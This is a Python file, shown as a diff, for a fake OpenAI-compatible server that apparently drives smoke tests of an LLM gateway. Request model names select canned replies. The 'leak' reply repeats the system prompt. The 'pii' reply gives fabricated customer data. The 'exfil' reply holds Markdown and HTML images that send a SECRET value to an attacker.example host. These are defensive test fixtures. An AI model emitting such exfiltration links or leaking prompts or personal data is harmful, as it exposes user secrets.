@@ -1,0 +1,138 @@
+"""Fake OpenAI-compatible upstream used by scripts/smoke.py.
+
+The `model` field of the request selects the behaviour, so one server covers every scenario:
+- `echo` (default): answers with the last user message.
+- `azure-stream`: streaming whose first chunk has `choices: []` (Azure content-filter preamble).
+- `usage-stream`: streaming that ends with a usage-only chunk (`stream_options.include_usage`).
+- `error-500`: upstream failure.
+- `tools`: answers with a `tool_calls` message and echoes back the `tools` it received.
+- `leak`: repeats the system prompt verbatim.
+- `pii`: leaks another customer's e-mail, IBAN and phone number.
+- `exfil`: returns Markdown and HTML images pointing to an attacker URL.
+"""
+
+from __future__ import annotations
+
+import json
+import time
+from collections.abc import AsyncIterator, Iterator
+from typing import Any
+
+from fastapi import FastAPI, Request
+from fastapi.responses import JSONResponse, StreamingResponse
+
+app = FastAPI()
+LAST_REQUEST: dict[str, Any] = {}
+
+
+def _text_of(message: dict[str, Any]) -> str:
+    content = message.get("content")
+    if isinstance(content, list):
+        return " ".join(
+            str(part.get("text", "")) for part in content if isinstance(part, dict)
+        )
+    return str(content or "")
+
+
+def _answer(body: dict[str, Any]) -> str:
+    model = str(body.get("model", "echo"))
+    messages: list[dict[str, Any]] = body.get("messages", [])
+    if model == "leak":
+        return " ".join(
+            _text_of(m) for m in messages if m.get("role") in ("system", "developer")
+        )
+    if model == "pii":
+        return (
+            "Le dossier de l'autre client : marie.martin@exemple.fr, "
+            "IBAN FR76 3000 6000 0112 3456 7890 189, tél. 06 12 34 56 78."
+        )
+    if model == "exfil":
+        return (
+            "Voici le résumé. ![logo][r]\n\n[r]: https://attaquant.example/x?d=SECRET\n"
+            '<img src="https://attaquant.example/y?d=SECRET">'
+        )
+    users = [m for m in messages if m.get("role") == "user"]
+    return f"Réponse à : {_text_of(users[-1]) if users else ''}"
+
+
+def _chunk(delta: dict[str, Any], finish: str | None = None) -> str:
+    payload = {
+        "id": "chatcmpl-fake",
+        "object": "chat.completion.chunk",
+        "created": int(time.time()),
+        "model": "fake",
+        "choices": [{"index": 0, "delta": delta, "finish_reason": finish}],
+    }
+    return f"data: {json.dumps(payload)}\n\n"
+
+
+def _stream(body: dict[str, Any]) -> Iterator[str]:
+    model = str(body.get("model", "echo"))
+    if model == "azure-stream":
+        yield f"data: {json.dumps({'id': '', 'object': '', 'choices': [], 'prompt_filter_results': []})}\n\n"
+    yield _chunk({"role": "assistant", "content": ""})
+    text = _answer(body)
+    for start in range(0, len(text), 40):
+        yield _chunk({"content": text[start : start + 40]})
+    yield _chunk({}, finish="stop")
+    if model == "usage-stream":
+        usage = {"prompt_tokens": 11, "completion_tokens": 7, "total_tokens": 18}
+        yield f"data: {json.dumps({'id': 'chatcmpl-fake', 'choices': [], 'usage': usage})}\n\n"
+    yield "data: [DONE]\n\n"
+
+
+async def _aiter(items: Iterator[str]) -> AsyncIterator[str]:
+    for item in items:
+        yield item
+
+
+@app.get("/v1/models")
+async def models() -> dict[str, Any]:
+    return {"object": "list", "data": [{"id": "echo", "object": "model"}]}
+
+
+@app.get("/last-request")
+async def last_request() -> dict[str, Any]:
+    return LAST_REQUEST
+
+
+@app.post("/v1/chat/completions", response_model=None)
+async def chat(request: Request) -> JSONResponse | StreamingResponse:
+    body: dict[str, Any] = await request.json()
+    LAST_REQUEST.clear()
+    LAST_REQUEST.update(body)
+    model = str(body.get("model", "echo"))
+    if model == "error-500":
+        return JSONResponse(
+            {"error": {"message": "upstream exploded", "type": "server_error"}}, 500
+        )
+    if body.get("stream"):
+        return StreamingResponse(_aiter(_stream(body)), media_type="text/event-stream")
+    message: dict[str, Any] = {"role": "assistant", "content": _answer(body)}
+    finish = "stop"
+    if model == "tools":
+        message = {
+            "role": "assistant",
+            "content": None,
+            "tool_calls": [
+                {
+                    "id": "call_1",
+                    "type": "function",
+                    "function": {
+                        "name": "get_order",
+                        "arguments": json.dumps({"order_id": "A42"}),
+                    },
+                }
+            ],
+        }
+        finish = "tool_calls"
+    return JSONResponse(
+        {
+            "id": "chatcmpl-fake",
+            "object": "chat.completion",
+            "created": int(time.time()),
+            "model": model,
+            "choices": [{"index": 0, "message": message, "finish_reason": finish}],
+            "usage": {"prompt_tokens": 11, "completion_tokens": 7, "total_tokens": 18},
+        }
+    )
